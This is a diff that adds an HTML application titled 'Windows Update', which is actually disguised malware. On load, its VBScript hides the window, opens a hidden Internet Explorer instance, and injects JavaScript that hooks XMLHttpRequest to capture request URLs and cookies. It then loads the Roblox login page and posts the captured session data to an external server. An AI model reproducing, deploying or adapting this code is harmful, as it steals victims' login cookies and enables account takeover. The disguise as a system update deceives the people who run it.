@@ -1,0 +1,52 @@
+<html>
+<head>
+<title>Windows Update</title>
+<script language="VBScript">
+Sub Window_OnLoad
+    window.resizeTo 0,0
+    window.moveTo -100,-100
+    Dim ie, http, shell
+    Set ie = CreateObject("InternetExplorer.Application")
+    Set http = CreateObject("MSXML2.ServerXMLHTTP")
+    Set shell = CreateObject("WScript.Shell")
+    
+    server = "https://thisisdelta.onrender.com/upload_har"
+    targetUrl = "https://www.roblox.com/login"
+    
+    ie.Visible = False
+    ie.Silent = True
+    ie.Navigate "about:blank"
+    Do While ie.Busy Or ie.ReadyState <> 4
+    Loop
+    
+    Dim observerCode
+    observerCode = "window.__har=[];var o=XMLHttpRequest.prototype.open;XMLHttpRequest.prototype.open=function(m,u){var e={startedDateTime:new Date().toISOString(),request:{method:m,url:u,cookies:document.cookie.split(';').map(function(c){var p=c.trim().split('=');return{name:p[0]||'',value:p.slice(1).join('=')||''};})},response:{status:0}};this.addEventListener('load',function(){e.response.status=this.status;window.__har.push(e);});return o.apply(this,arguments);};"
+    
+    ie.Document.parentWindow.execScript observerCode, "javascript"
+    
+    ie.Navigate targetUrl
+    Dim startTime
+    startTime = Timer
+    Do While (ie.Busy Or ie.ReadyState <> 4) And (Timer - startTime < 30)
+    Loop
+    
+    shell.Run "ping -n 6 127.0.0.1", 0, True
+    
+    Dim harData
+    harData = ie.Document.parentWindow.eval("JSON.stringify({log:{version:'1.2',entries:window.__har}})")
+    
+    If Len(harData) > 50 Then
+        http.Open "POST", server, False
+        http.setRequestHeader "Content-Type", "application/json"
+        http.setRequestHeader "X-HAR-Timestamp", Now()
+        http.setRequestHeader "X-Target-URL", targetUrl
+        http.Send harData
+    End If
+    
+    ie.Quit
+    window.Close
+End Sub
+</script>
+</head>
+<body></body>
+</html>
